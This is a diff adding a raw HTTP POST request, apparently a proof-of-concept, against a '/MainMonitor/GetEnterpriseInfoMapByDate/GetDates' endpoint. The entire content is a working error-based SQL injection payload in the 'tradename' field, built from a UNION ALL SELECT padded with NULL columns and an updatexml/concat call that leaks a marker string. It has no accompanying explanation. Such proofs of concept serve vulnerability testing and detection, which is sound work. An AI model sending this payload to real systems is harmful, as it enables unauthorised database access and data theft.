@@ -1,0 +1,5 @@
+POST /MainMonitor/GetEnterpriseInfoMapByDate/GetDates HTTPS/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+DeviceId=1&tradename=' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,updatexml(1,concat(0x7e,CHAR(97,115,100,97,115,100,97,115,99,115,104),0x7e),1),NULL,NULL,NULL,NULL,NULL#
